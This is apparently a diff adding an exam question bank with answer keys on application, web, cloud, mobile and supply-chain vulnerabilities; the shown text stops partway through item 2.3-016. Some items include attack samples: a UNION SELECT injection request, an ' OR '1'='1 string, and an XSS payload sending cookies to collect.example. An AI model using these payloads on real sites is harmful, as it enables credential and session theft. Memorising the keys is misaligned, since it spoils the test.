@@ -1,0 +1,999 @@
+{
+  "objective_id": "2.3",
+  "questions": [
+    {
+      "id": "2.3-001",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.application"
+      ],
+      "type": "single",
+      "style": "scenario",
+      "difficulty": 2,
+      "concept": "buffer-overflow",
+      "stem": "A code review of a manufacturer's label-printing service finds this function. Testers report that sending a product code longer than 1,000 characters crashes the service, and they believe it could be turned into code execution.\n\n```c\nvoid set_code(char *input) {\n    char code[24];\n    strcpy(code, input);\n}\n```\n\nWhich vulnerability is present?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Race condition",
+          "correct": false,
+          "rationale": "Nothing depends on the timing of two operations; the problem is the size of the input.",
+          "misconception": "Associates crashes under load with timing flaws.",
+          "concept": "race-condition"
+        },
+        {
+          "key": "B",
+          "text": "Buffer overflow",
+          "correct": true,
+          "rationale": "strcpy copies input of any length into a 24-byte buffer, overwriting adjacent memory.",
+          "concept": "buffer-overflow"
+        },
+        {
+          "key": "C",
+          "text": "SQL injection",
+          "correct": false,
+          "rationale": "No database query is built from the input.",
+          "misconception": "Treats any unvalidated input as SQL injection.",
+          "concept": "sql-injection"
+        },
+        {
+          "key": "D",
+          "text": "Memory injection",
+          "correct": false,
+          "rationale": "Memory injection inserts code into another running process; here the program itself overruns its own buffer with input.",
+          "misconception": "Confuses overrunning a buffer with injecting code into a process.",
+          "concept": "memory-injection"
+        }
+      ],
+      "explanation": "`strcpy` copies until it reaches the end of the source string and never checks the destination size. Input longer than 24 bytes overruns `code` and overwrites adjacent stack memory, potentially including the return address, which can turn a crash into code execution. Fixes include bounded copies such as `snprintf(code, sizeof code, \"%s\", input)`, validating input length, or using a memory-safe language; DEP, ASLR and stack canaries make exploitation harder.",
+      "teaching_point": "Writing more data into a fixed-size buffer than it can hold, without bounds checking, is a buffer overflow.",
+      "reinforcement_example": "A home router's web interface crashes when given a 5,000-character Wi-Fi network name, and researchers use the overflow to run their own code on the router.",
+      "refs": [
+        "official:2.3",
+        "guide:p16"
+      ]
+    },
+    {
+      "id": "2.3-002",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.application"
+      ],
+      "type": "single",
+      "style": "best",
+      "difficulty": 3,
+      "concept": "race-condition",
+      "stem": "An online retailer finds that some customers have spent gift cards twice. Logs show pairs of redemption requests for the same card arriving within a few milliseconds. Each request checks that the balance is sufficient and then, as a separate step, deducts the amount. Which fix BEST addresses the underlying vulnerability?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Limit the length of the gift card number field",
+          "correct": false,
+          "rationale": "Input length relates to buffer overflows, not to a gap between checking and using the balance.",
+          "misconception": "Applies a buffer overflow fix to a timing flaw.",
+          "concept": "buffer-overflow"
+        },
+        {
+          "key": "B",
+          "text": "Use parameterised queries for the balance lookup",
+          "correct": false,
+          "rationale": "Parameterised queries stop SQL injection, but nothing malicious is being injected into the query.",
+          "misconception": "Applies an injection fix to a timing flaw.",
+          "concept": "sql-injection"
+        },
+        {
+          "key": "C",
+          "text": "Require code signing on the checkout application",
+          "correct": false,
+          "rationale": "Code signing protects update integrity; it does not change how concurrent requests are processed.",
+          "misconception": "Confuses update integrity with transaction logic.",
+          "concept": "malicious-update"
+        },
+        {
+          "key": "D",
+          "text": "Perform the balance check and deduction as one atomic, locked transaction",
+          "correct": true,
+          "rationale": "Making check and use indivisible removes the window in which a second request can pass the same check.",
+          "concept": "race-condition"
+        }
+      ],
+      "explanation": "This is a time-of-check to time-of-use (TOCTOU) race condition. Both requests check the balance (time-of-check) before either deducts it (time-of-use), so both succeed. The fix is to make the check and the update a single atomic operation, for example a database transaction that locks the row, or an update that only succeeds if the balance is still sufficient.",
+      "teaching_point": "Race conditions are fixed by making the check and the use atomic so the state cannot change in between.",
+      "reinforcement_example": "A setuid program checks that a user may write to /tmp/report, then opens it a moment later; an attacker swaps the file for a link to /etc/passwd in that gap. Opening the file once and checking the handle closes the race.",
+      "refs": [
+        "official:2.3",
+        "guide:p16"
+      ]
+    },
+    {
+      "id": "2.3-003",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.application"
+      ],
+      "type": "single",
+      "style": "comparison",
+      "difficulty": 3,
+      "concept": "memory-injection",
+      "stem": "An EDR alert at a building society shows that a legitimate, signed Windows service process has begun connecting to an unknown external server. Analysis finds executable code in the process's memory that does not match its file on disk. The code was written into the process by a script launched from a phishing attachment, and no new malware file was saved to disk. Which vulnerability type BEST describes this activity?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Memory injection",
+          "correct": true,
+          "rationale": "Malicious code was placed into a trusted running process's memory and executed there, avoiding a separate file on disk.",
+          "concept": "memory-injection"
+        },
+        {
+          "key": "B",
+          "text": "Buffer overflow",
+          "correct": false,
+          "rationale": "No oversized input overran a buffer; code was deliberately written into another process.",
+          "misconception": "Assumes any memory-based attack is a buffer overflow.",
+          "concept": "buffer-overflow"
+        },
+        {
+          "key": "C",
+          "text": "Malicious update",
+          "correct": false,
+          "rationale": "The code did not arrive through the service's update mechanism.",
+          "misconception": "Assumes unexpected code in a signed process must have come from an update.",
+          "concept": "malicious-update"
+        },
+        {
+          "key": "D",
+          "text": "Race condition",
+          "correct": false,
+          "rationale": "There is no timing gap between a check and a use being exploited.",
+          "misconception": "Associates unexpected behaviour with timing flaws.",
+          "concept": "race-condition"
+        }
+      ],
+      "explanation": "Memory injection places malicious code into the memory of a running, usually trusted, process (for example by DLL injection or process hollowing) so it runs under that process's identity. Because nothing new is written to disk, file-based antivirus may miss it, which is typical of fileless malware. A buffer overflow, by contrast, is a flaw in how a program handles oversized input. The attacker here already had code running (the script) and used injection to hide.",
+      "teaching_point": "Memory injection hides malicious code inside a legitimate running process; buffer overflow overruns a buffer with crafted input.",
+      "reinforcement_example": "Malware on a law firm's PC hollows out a newly started copy of notepad.exe and replaces its code in memory with a keylogger, so Task Manager shows only Notepad.",
+      "refs": [
+        "official:2.3"
+      ]
+    },
+    {
+      "id": "2.3-004",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.application",
+        "2.3.supply-chain"
+      ],
+      "type": "single",
+      "style": "scenario",
+      "difficulty": 2,
+      "concept": "malicious-update",
+      "stem": "A logistics company's fleet tracking application installs its normal monthly update automatically. Weeks later the vendor announces that attackers had breached its build server and inserted a backdoor into that release, which was signed and distributed to all customers. Which vulnerability type BEST describes how the backdoor reached the logistics company?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Zero-day",
+          "correct": false,
+          "rationale": "The issue is not an unpatched flaw being exploited; malicious code arrived through a trusted update.",
+          "misconception": "Assumes anything nobody detected in advance is a zero-day.",
+          "concept": "zero-day"
+        },
+        {
+          "key": "B",
+          "text": "Side loading",
+          "correct": false,
+          "rationale": "The update came from the official vendor channel, not from an unofficial source.",
+          "misconception": "Confuses an official channel with an unofficial one.",
+          "concept": "side-loading"
+        },
+        {
+          "key": "C",
+          "text": "Malicious update",
+          "correct": true,
+          "rationale": "The application's trusted update channel delivered malware inserted at the vendor.",
+          "concept": "malicious-update"
+        },
+        {
+          "key": "D",
+          "text": "Race condition",
+          "correct": false,
+          "rationale": "No timing flaw is involved.",
+          "misconception": "Picks an application vulnerability without matching the clue.",
+          "concept": "race-condition"
+        }
+      ],
+      "explanation": "A malicious update abuses the trust placed in an application's update process. Here the vendor's build pipeline was compromised, so the update was even correctly signed. This also illustrates a software provider supply chain vulnerability. Defences include staging and testing updates before wide roll-out, monitoring for abnormal behaviour after updates, and assessing vendors' build security; signature checks are necessary but cannot catch malware signed by the vendor's own compromised pipeline.",
+      "teaching_point": "Malware delivered through an application's legitimate update channel is a malicious update, even if it is correctly signed.",
+      "reinforcement_example": "An office app downloads updates over plain HTTP without checking signatures, and an attacker on hotel Wi-Fi substitutes a trojanised installer: a malicious update through a weak update mechanism.",
+      "refs": [
+        "official:2.3",
+        "guide:p15"
+      ]
+    },
+    {
+      "id": "2.3-005",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.os-web"
+      ],
+      "type": "single",
+      "style": "scenario",
+      "difficulty": 2,
+      "concept": "sql-injection",
+      "stem": "A web application firewall at an online kitchenware shop logs the following request:\n\n```\nGET /products?category=kettles'%20UNION%20SELECT%20username,password%20FROM%20customers-- HTTP/1.1\n```\n\nThe response contained customer usernames and password hashes. Which vulnerability did the attacker exploit?",
+      "options": [
+        {
+          "key": "A",
+          "text": "SQL injection",
+          "correct": true,
+          "rationale": "Input in the category parameter was inserted into a database query, letting the attacker append a UNION SELECT.",
+          "concept": "sql-injection"
+        },
+        {
+          "key": "B",
+          "text": "Cross-site scripting",
+          "correct": false,
+          "rationale": "No script is injected for other users' browsers; the payload is SQL that runs on the database.",
+          "misconception": "Treats any malicious input in a URL as XSS.",
+          "concept": "cross-site-scripting"
+        },
+        {
+          "key": "C",
+          "text": "Buffer overflow",
+          "correct": false,
+          "rationale": "The input is short and changes query logic rather than overrunning memory.",
+          "misconception": "Assumes unusual input is always a memory flaw.",
+          "concept": "buffer-overflow"
+        },
+        {
+          "key": "D",
+          "text": "Race condition",
+          "correct": false,
+          "rationale": "There is no timing element.",
+          "misconception": "Picks an unrelated application flaw.",
+          "concept": "race-condition"
+        }
+      ],
+      "explanation": "The quote closes the intended string, `UNION SELECT username,password FROM customers` appends a second query, and `--` comments out the rest. That is SQL injection: user input became part of the SQL statement. The primary fix is parameterised queries (prepared statements), supported by input validation and a least-privilege database account that cannot read tables it does not need.",
+      "teaching_point": "When input changes the logic of a database query, the vulnerability is SQL injection; fix it with parameterised queries.",
+      "reinforcement_example": "A council's planning search box accepts `' OR '1'='1` and returns every application in the database, including those marked confidential.",
+      "refs": [
+        "official:2.3",
+        "guide:p16"
+      ]
+    },
+    {
+      "id": "2.3-006",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.os-web"
+      ],
+      "type": "single",
+      "style": "scenario",
+      "difficulty": 2,
+      "concept": "cross-site-scripting",
+      "stem": "A university's student forum lets users post comments. A student posts the comment below. Afterwards, every user who views the thread has their session cookie sent to an external server.\n\n```\nGood luck with exams! <script>new Image().src='https://collect.example/c?'+document.cookie</script>\n```\n\nWhich vulnerability does the forum have?",
+      "options": [
+        {
+          "key": "A",
+          "text": "SQL injection",
+          "correct": false,
+          "rationale": "The payload is script that runs in browsers, not SQL that runs on the database.",
+          "misconception": "Treats every injection as SQL injection.",
+          "concept": "sql-injection"
+        },
+        {
+          "key": "B",
+          "text": "Buffer overflow",
+          "correct": false,
+          "rationale": "Nothing overruns memory; the forum faithfully stores and displays the script.",
+          "misconception": "Assumes injected code must exploit memory.",
+          "concept": "buffer-overflow"
+        },
+        {
+          "key": "C",
+          "text": "Stored cross-site scripting",
+          "correct": true,
+          "rationale": "The forum saves untrusted script and serves it unencoded, so it runs in every viewer's browser.",
+          "concept": "cross-site-scripting"
+        },
+        {
+          "key": "D",
+          "text": "Misconfiguration",
+          "correct": false,
+          "rationale": "The core flaw is that output is not encoded, a coding vulnerability in how input is displayed.",
+          "misconception": "Treats a coding flaw as a settings problem.",
+          "concept": "misconfiguration"
+        }
+      ],
+      "explanation": "Cross-site scripting occurs when a site includes untrusted input in its pages without encoding, so the browser treats it as code from the trusted site. Because the comment is saved and shown to every visitor, this is stored (persistent) XSS. Fixes include context-aware output encoding, input validation, a Content Security Policy, and HttpOnly cookies so scripts cannot read session tokens.",
+      "teaching_point": "Injected script that runs in other users' browsers is cross-site scripting; stored XSS is saved by the site and served to every viewer.",
+      "reinforcement_example": "A crafted link to a bank's search page includes a script in the query string, which the page reflects back unencoded to whoever clicks it: reflected XSS.",
+      "refs": [
+        "official:2.3",
+        "guide:p16"
+      ]
+    },
+    {
+      "id": "2.3-007",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.hardware"
+      ],
+      "type": "single",
+      "style": "scenario",
+      "difficulty": 2,
+      "concept": "firmware-vulnerability",
+      "stem": "At a government contractor, malware keeps reappearing on several laptops even after the drives are replaced and the operating system reinstalled from clean media. Investigators find malicious code in the laptops' UEFI. Which vulnerability type is involved?",
+      "options": [
+        {
+          "key": "A",
+          "text": "OS-based",
+          "correct": false,
+          "rationale": "Reinstalling the OS did not remove it, which shows the problem sits beneath the operating system.",
+          "misconception": "Assumes all persistent malware lives in the operating system.",
+          "concept": "os-based-vulnerability"
+        },
+        {
+          "key": "B",
+          "text": "Firmware",
+          "correct": true,
+          "rationale": "UEFI is firmware stored on the motherboard, so malware there survives drive replacement and OS reinstallation.",
+          "concept": "firmware-vulnerability"
+        },
+        {
+          "key": "C",
+          "text": "Legacy",
+          "correct": false,
+          "rationale": "Nothing indicates the laptops are old systems kept for business dependency.",
+          "misconception": "Associates hard-to-remove problems with old hardware.",
+          "concept": "legacy-system"
+        },
+        {
+          "key": "D",
+          "text": "Memory injection",
+          "correct": false,
+          "rationale": "Memory injection lives in running process memory and does not survive a reinstall.",
+          "misconception": "Confuses persistence in firmware with hiding in process memory.",
+          "concept": "memory-injection"
+        }
+      ],
+      "explanation": "Firmware is low-level software on hardware components, such as UEFI or BIOS, that runs before the operating system. Malware in firmware survives OS reinstalls and drive replacement and may be invisible to OS-based security tools. Defences include vendor firmware updates, Secure Boot and measured boot, signed firmware, and reflashing firmware from trusted images during recovery.",
+      "teaching_point": "Firmware vulnerabilities sit beneath the OS, so firmware malware can survive reinstallation and drive replacement.",
+      "reinforcement_example": "A batch of office printers runs years-old firmware with a known remote code execution flaw; patching Windows on the PCs does nothing to fix it.",
+      "refs": [
+        "official:2.3",
+        "guide:p16"
+      ]
+    },
+    {
+      "id": "2.3-008",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.hardware"
+      ],
+      "type": "single",
+      "style": "comparison",
+      "difficulty": 3,
+      "concept": "end-of-life",
+      "stem": "A law firm bought its core network switches four years ago. Last month the manufacturer announced that it will release no further firmware or security updates for that model. The switches still work well and the firm has no special dependency on them. Which term BEST describes the switches' security status?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Legacy",
+          "correct": false,
+          "rationale": "Legacy describes older systems kept because the business depends on them; these are recent, replaceable switches whose defining issue is the end of vendor updates.",
+          "misconception": "Treats end-of-life and legacy as interchangeable.",
+          "concept": "legacy-system"
+        },
+        {
+          "key": "B",
+          "text": "Zero-day",
+          "correct": false,
+          "rationale": "A zero-day is an unknown or unpatched flaw; no specific flaw is described.",
+          "misconception": "Equates 'no future patches' with 'no patch for a known exploit'.",
+          "concept": "zero-day"
+        },
+        {
+          "key": "C",
+          "text": "Misconfiguration",
+          "correct": false,
+          "rationale": "Nothing about the switches' settings is described.",
+          "misconception": "Assumes every vulnerability is a settings issue.",
+          "concept": "misconfiguration"
+        },
+        {
+          "key": "D",
+          "text": "End-of-life",
+          "correct": true,
+          "rationale": "The vendor has ended updates for the model, so any future vulnerability will never be fixed.",
+          "concept": "end-of-life"
+        }
+      ],
+      "explanation": "End-of-life means the vendor no longer supports a product with updates, so newly discovered vulnerabilities stay open. Legacy describes older technology that remains in use because the organisation depends on it, and a legacy system may or may not still be supported. The decisive clues here are the vendor's announcement and the switches' relative youth with no dependency, which point to end-of-life. The firm should plan replacement and, meanwhile, restrict management access and monitor closely.",
+      "teaching_point": "End-of-life means the vendor has stopped issuing updates; legacy means old technology still relied on, which may or may not be supported.",
+      "reinforcement_example": "A port authority still runs a 1990s cargo control system because its processes depend on it; a specialist contractor still supports it, so it is legacy but not end-of-life.",
+      "refs": [
+        "official:2.3"
+      ]
+    },
+    {
+      "id": "2.3-009",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.virtualisation-cloud"
+      ],
+      "type": "single",
+      "style": "scenario",
+      "difficulty": 1,
+      "concept": "vm-escape",
+      "stem": "A cloud hosting company reports that a customer's virtual machine ran an exploit against a flaw in the hypervisor's virtual network driver, which let the customer's code execute on the physical host and access other customers' VMs. Which vulnerability does this describe?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Resource reuse",
+          "correct": false,
+          "rationale": "Resource reuse exposes leftover data on reallocated resources; here the attacker broke isolation to control the host.",
+          "misconception": "Treats any cross-tenant exposure as resource reuse.",
+          "concept": "resource-reuse"
+        },
+        {
+          "key": "B",
+          "text": "Memory injection",
+          "correct": false,
+          "rationale": "The attacker did not inject code into a process; they broke out of the VM boundary.",
+          "misconception": "Confuses process injection with breaking hypervisor isolation.",
+          "concept": "memory-injection"
+        },
+        {
+          "key": "C",
+          "text": "VM escape",
+          "correct": true,
+          "rationale": "Code in a guest broke out of isolation to run on the host and reach other VMs.",
+          "concept": "vm-escape"
+        },
+        {
+          "key": "D",
+          "text": "Legacy",
+          "correct": false,
+          "rationale": "Nothing indicates outdated systems kept for business dependency.",
+          "misconception": "Picks a hardware lifecycle term without evidence.",
+          "concept": "legacy-system"
+        }
+      ],
+      "explanation": "VM escape is when code in a guest VM breaks out of its isolation to interact with the hypervisor or host. It is rare but critical because the host controls every VM on it. Controls include prompt hypervisor patching, disabling unnecessary virtual devices and guest-to-host sharing, and not mixing very different trust levels on one host.",
+      "teaching_point": "A guest breaking out to the hypervisor or host is VM escape.",
+      "reinforcement_example": "A malware analyst's sandbox VM is used to detonate a sample that exploits a shared-folder feature to write files onto the analyst's host machine: VM escape.",
+      "refs": [
+        "official:2.3",
+        "guide:p16"
+      ]
+    },
+    {
+      "id": "2.3-010",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.virtualisation-cloud"
+      ],
+      "type": "single",
+      "style": "best",
+      "difficulty": 3,
+      "concept": "resource-reuse",
+      "stem": "A security researcher creates a new virtual machine with a cloud provider, then runs a disk recovery tool on its freshly allocated storage volume. She recovers fragments of database files belonging to another customer. She never accessed the hypervisor or any other running VM. Which vulnerability BEST explains her findings?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Resource reuse",
+          "correct": true,
+          "rationale": "Storage previously used by another tenant was reallocated without being cleared, exposing leftover data.",
+          "concept": "resource-reuse"
+        },
+        {
+          "key": "B",
+          "text": "VM escape",
+          "correct": false,
+          "rationale": "She never broke out of her VM or reached the hypervisor; the data was on resources assigned to her.",
+          "misconception": "Assumes any cross-tenant data exposure requires breaking out of a VM.",
+          "concept": "vm-escape"
+        },
+        {
+          "key": "C",
+          "text": "Memory injection",
+          "correct": false,
+          "rationale": "No code was injected into any process.",
+          "misconception": "Treats any unexpected data access as code injection.",
+          "concept": "memory-injection"
+        },
+        {
+          "key": "D",
+          "text": "Malicious update",
+          "correct": false,
+          "rationale": "No update mechanism was involved.",
+          "misconception": "Picks an unrelated application flaw.",
+          "concept": "malicious-update"
+        }
+      ],
+      "explanation": "Resource reuse is when memory, storage or other resources are reassigned to another VM or tenant without being properly cleared, so the new owner can read the old data. The scenario explicitly rules out VM escape: the researcher stayed inside her own VM and only read storage that had been allocated to her. Controls include zeroing or securely wiping resources before reallocation and encrypting data at rest with per-tenant keys, so leftover blocks are unreadable.",
+      "teaching_point": "Data left on reallocated memory or storage that a new tenant can read is resource reuse; breaking out to the host is VM escape.",
+      "reinforcement_example": "On a shared virtual desktop server, a user's new session receives memory pages still containing a previous user's document text because the memory was not cleared.",
+      "refs": [
+        "official:2.3"
+      ]
+    },
+    {
+      "id": "2.3-011",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.supply-chain"
+      ],
+      "type": "single",
+      "style": "scenario",
+      "difficulty": 1,
+      "concept": "supply-chain-service-provider",
+      "stem": "A chain of dental practices outsources payroll to a specialist bureau, which stores staff names, addresses and bank details. The bureau suffers a breach and the practices' staff data is stolen, although the practices' own systems were not touched. Which type of supply chain vulnerability does this BEST represent?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Hardware provider",
+          "correct": false,
+          "rationale": "No physical equipment was involved.",
+          "misconception": "Treats every supplier as a hardware supplier.",
+          "concept": "supply-chain-hardware-provider"
+        },
+        {
+          "key": "B",
+          "text": "Service provider",
+          "correct": true,
+          "rationale": "The weakness lay with a third party providing an outsourced service and holding the practices' data.",
+          "concept": "supply-chain-service-provider"
+        },
+        {
+          "key": "C",
+          "text": "Software provider",
+          "correct": false,
+          "rationale": "The bureau delivers a payroll service rather than software the practices run themselves.",
+          "misconception": "Assumes any provider using software is a software provider.",
+          "concept": "supply-chain-software-provider"
+        },
+        {
+          "key": "D",
+          "text": "Misconfiguration",
+          "correct": false,
+          "rationale": "No configuration of the practices' systems is described.",
+          "misconception": "Assumes every breach is caused by the victim's settings.",
+          "concept": "misconfiguration"
+        }
+      ],
+      "explanation": "Supply chain vulnerabilities are classified by what the provider supplies. A payroll bureau provides an outsourced service and holds the customer's data, so its weaknesses become the customer's risk: a service provider vulnerability. Controls include due diligence before contracting, contractual security requirements, assurance reports or audits, and sharing only the data the provider needs.",
+      "teaching_point": "A breach at an outsourced service that holds or processes your data is a service provider supply chain vulnerability.",
+      "reinforcement_example": "A university's outsourced data centre operator misconfigures its own firewall, exposing the university's hosted servers: a service provider vulnerability.",
+      "refs": [
+        "official:2.3"
+      ]
+    },
+    {
+      "id": "2.3-012",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.crypto-misconfig"
+      ],
+      "type": "multi",
+      "style": "scenario",
+      "difficulty": 2,
+      "concept": "cryptographic-vulnerability",
+      "stem": "An audit of a building society's customer portal produces the findings below. Which TWO findings are cryptographic vulnerabilities? (Select TWO.)",
+      "options": [
+        {
+          "key": "A",
+          "text": "The web server accepts TLS 1.0 connections",
+          "correct": true,
+          "rationale": "TLS 1.0 is a deprecated protocol version (RFC 8996) with known weaknesses.",
+          "concept": "cryptographic-vulnerability"
+        },
+        {
+          "key": "B",
+          "text": "Directory listing is enabled on the static content folder",
+          "correct": false,
+          "rationale": "This is a misconfiguration exposing file names, not a weakness in cryptography.",
+          "misconception": "Treats every insecure setting as cryptographic.",
+          "concept": "misconfiguration"
+        },
+        {
+          "key": "C",
+          "text": "Customer passwords are stored as unsalted MD5 hashes",
+          "correct": true,
+          "rationale": "MD5 is fast and broken for security use, and no salt allows precomputed cracking.",
+          "concept": "cryptographic-vulnerability"
+        },
+        {
+          "key": "D",
+          "text": "Detailed error pages show the database server version",
+          "correct": false,
+          "rationale": "Verbose errors are a misconfiguration that leaks information.",
+          "misconception": "Associates information disclosure with cryptography.",
+          "concept": "misconfiguration"
+        },
+        {
+          "key": "E",
+          "text": "An administrator account has no MFA enforced",
+          "correct": false,
+          "rationale": "This is an identity and configuration weakness, not a cryptographic one.",
+          "misconception": "Confuses authentication strength with cryptographic algorithms.",
+          "concept": "misconfiguration"
+        }
+      ],
+      "explanation": "Cryptographic vulnerabilities involve weak or deprecated algorithms and protocols, short keys, poor key management or flawed implementation. TLS 1.0 is deprecated and should be replaced with TLS 1.2 or 1.3. Unsalted MD5 password hashes can be cracked rapidly; a salted, deliberately slow function such as bcrypt, scrypt, Argon2 or PBKDF2 should be used. The other findings are misconfigurations: insecure settings that are fixed through hardening baselines.",
+      "teaching_point": "Weak or deprecated algorithms, protocols and key handling are cryptographic vulnerabilities; insecure settings and permissions are misconfigurations.",
+      "reinforcement_example": "A VPN gateway still offers 3DES and a 1024-bit RSA certificate: both cryptographic vulnerabilities, while leaving its admin page reachable from the internet is a misconfiguration.",
+      "refs": [
+        "official:2.3"
+      ],
+      "select": 2
+    },
+    {
+      "id": "2.3-013",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.crypto-misconfig",
+        "2.3.virtualisation-cloud"
+      ],
+      "type": "single",
+      "style": "scenario",
+      "difficulty": 1,
+      "concept": "misconfiguration",
+      "stem": "A research group at a university created a cloud storage bucket to share anonymised results with a partner and set it to allow public read access. Months later the bucket also holds identifiable participant data, which is discovered by someone scanning for open buckets. The cloud provider's systems worked as designed. Which vulnerability type is this?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Resource reuse",
+          "correct": false,
+          "rationale": "No reallocated resource exposed leftover data; the bucket itself was publicly readable.",
+          "misconception": "Treats any cloud data exposure as a tenant isolation failure.",
+          "concept": "resource-reuse"
+        },
+        {
+          "key": "B",
+          "text": "VM escape",
+          "correct": false,
+          "rationale": "No virtual machine broke isolation.",
+          "misconception": "Associates every cloud incident with hypervisor flaws.",
+          "concept": "vm-escape"
+        },
+        {
+          "key": "C",
+          "text": "Cryptographic vulnerability",
+          "correct": false,
+          "rationale": "The problem is who could access the data, not the strength of any encryption.",
+          "misconception": "Assumes data exposure always means weak encryption.",
+          "concept": "cryptographic-vulnerability"
+        },
+        {
+          "key": "D",
+          "text": "Misconfiguration",
+          "correct": true,
+          "rationale": "The customer set the bucket's access too permissively; nothing in the provider's platform was faulty.",
+          "concept": "misconfiguration"
+        }
+      ],
+      "explanation": "Public storage buckets are a classic cloud misconfiguration. Under the shared responsibility model the provider secures its infrastructure, but the customer configures access to its own data. Controls include blocking public access by default, configuration scanning, data classification and regular access reviews.",
+      "teaching_point": "Insecure settings such as publicly readable cloud storage are misconfigurations, and the customer is responsible for them.",
+      "reinforcement_example": "A SaaS start-up's cloud firewall rule allows inbound database connections from 0.0.0.0/0 because a developer needed quick access from home: a misconfiguration.",
+      "refs": [
+        "official:2.3",
+        "guide:p16"
+      ]
+    },
+    {
+      "id": "2.3-014",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.mobile"
+      ],
+      "type": "single",
+      "style": "scenario",
+      "difficulty": 1,
+      "concept": "side-loading",
+      "stem": "A sales representative at a pharmaceutical company wants a paid navigation app for free. She enables \"install unknown apps\" for her phone's browser and installs an APK file downloaded from a forum. The phone's operating system has not been modified. Which mobile vulnerability does this BEST describe?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Side loading",
+          "correct": true,
+          "rationale": "Installing an app from outside the official store, here an APK from a forum, is side loading.",
+          "concept": "side-loading"
+        },
+        {
+          "key": "B",
+          "text": "Jailbreaking",
+          "correct": false,
+          "rationale": "The OS was not modified to remove its restrictions; she changed a normal setting.",
+          "misconception": "Believes installing unofficial apps always requires jailbreaking or rooting.",
+          "concept": "jailbreaking"
+        },
+        {
+          "key": "C",
+          "text": "Malicious update",
+          "correct": false,
+          "rationale": "The app was newly installed from an unofficial source, not delivered through an update channel.",
+          "misconception": "Confuses installation source with update channel.",
+          "concept": "malicious-update"
+        },
+        {
+          "key": "D",
+          "text": "Zero-day",
+          "correct": false,
+          "rationale": "No unknown or unpatched flaw is described.",
+          "misconception": "Treats any risky app as a zero-day.",
+          "concept": "zero-day"
+        }
+      ],
+      "explanation": "Side loading means installing apps from outside the official store. Side-loaded apps skip store review and are often trojanised copies of paid apps. On Android it needs only the \"install unknown apps\" permission, not rooting. MDM policies can block unknown sources and allow only managed app stores.",
+      "teaching_point": "Installing an app from outside the official app store is side loading, which does not require modifying the OS.",
+      "reinforcement_example": "An employee installs a 'free VPN' APK sent in a messaging app link, and it turns out to forward all his traffic to the app's operator.",
+      "refs": [
+        "official:2.3"
+      ]
+    },
+    {
+      "id": "2.3-015",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.mobile"
+      ],
+      "type": "single",
+      "style": "comparison",
+      "difficulty": 2,
+      "concept": "jailbreaking",
+      "stem": "An engineer at a manufacturer uses a tool that exploits a flaw in his company-provided iPhone to remove the operating system's restrictions, giving him root-level control so he can install unofficial system tweaks. The MDM platform then flags the device as non-compliant. Which term BEST describes what he did?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Side loading",
+          "correct": false,
+          "rationale": "Side loading is installing apps from outside the store; he modified the OS itself to gain root control.",
+          "misconception": "Treats any unofficial customisation as side loading.",
+          "concept": "side-loading"
+        },
+        {
+          "key": "B",
+          "text": "Jailbreaking",
+          "correct": true,
+          "rationale": "Exploiting an iPhone to remove OS restrictions and gain root-level control is jailbreaking.",
+          "concept": "jailbreaking"
+        },
+        {
+          "key": "C",
+          "text": "Rooting",
+          "correct": false,
+          "rationale": "Rooting is the equivalent term for Android devices; for an iPhone the term is jailbreaking.",
+          "misconception": "Uses the Android term for an iOS device."
+        },
+        {
+          "key": "D",
+          "text": "Memory injection",
+          "correct": false,
+          "rationale": "The aim and result are removal of OS restrictions, not hiding code in a process.",
+          "misconception": "Focuses on the exploit technique rather than the outcome.",
+          "concept": "memory-injection"
+        }
+      ],
+      "explanation": "Jailbreaking (iOS) and rooting (Android) remove the operating system's built-in restrictions to gain full control. This undermines the app sandbox and code-signing protections, lets malware gain elevated privileges, can stop official updates, and can let the device evade MDM policies, which is why many MDM platforms detect and block jailbroken devices. Side loading is narrower: it is about where apps come from.",
+      "teaching_point": "Removing iOS restrictions to gain root control is jailbreaking (rooting on Android); it weakens the whole device's security model.",
+      "reinforcement_example": "A warehouse supervisor unlocks the bootloader on his Android scanner and installs a root management app so he can change system files: rooting, which MDM should detect.",
+      "refs": [
+        "official:2.3"
+      ]
+    },
+    {
+      "id": "2.3-016",
+      "objective_id": "2.3",
+      "topics": [
+        "2.3.zero-day"
+      ],
+      "type": "single",
+      "style": "negative",
+      "difficulty": 2,
+      "concept": "zero-day",
+      "stem": "An NHS-style healthcare trust learns from a government advisory that attackers are actively exploiting a flaw in its remote access gateway. The vendor has confirmed the flaw but has NOT yet released a patch. Which action would be LEAST effective at reducing the trust's risk until a patch is available?",
+      "options": [
+        {
+          "key": "A",
+          "text": "Applying the vendor's published temporary workaround",
+          "correct": false,
+          "rationale": "Vendor workarounds are often the best available mitigation for a zero-day.",
+          "misconception": "Underestimates interim mitigations when no patch exists."
+        },
+        {
+          "key": "B",
+          "text": "Restricting access to the gateway to known address ranges and requiring MFA",
+          "correct": false,
+          "rationale": "Reducing exposure limits who can reach the vulnerable service, a strong layered control.",
+          "misconception": "Overlooks attack surface reduction as a zero-day defence."
+        },
+        {
+          "key": "C",
+          "text": "Relying on existing signature-based antivirus to detect the exploit",
+          "correct": true,
+          "rationale": "Signatures depend on known patterns; an exploit for a new flaw is unlikely to be recognised, so this adds little.",
+          "concept": "zero-day"
+        },
+        {
+          "key": "D",
